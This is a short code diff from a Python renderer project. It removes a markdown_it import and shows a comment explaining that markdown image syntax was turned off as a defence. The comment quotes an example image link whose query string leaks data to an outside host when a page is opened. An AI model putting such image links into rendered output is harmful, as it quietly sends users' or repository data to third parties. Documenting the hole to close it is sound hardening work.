@@ -11,7 +11,6 @@ import html as _html
 from crawl.core.render import markdown_parser, md_cell, md_heading, md_line, md_quote
 from crawl.core.theme import DARK_TOKENS, HEAD_ASSETS, TOKENS
 
-from markdown_it import MarkdownIt
 
 # coderay-q2r.53: image syntax is off. `![x](https://host/p?leak=...)` became a
 # live <img> that fires on page open, an egress channel from repo text via
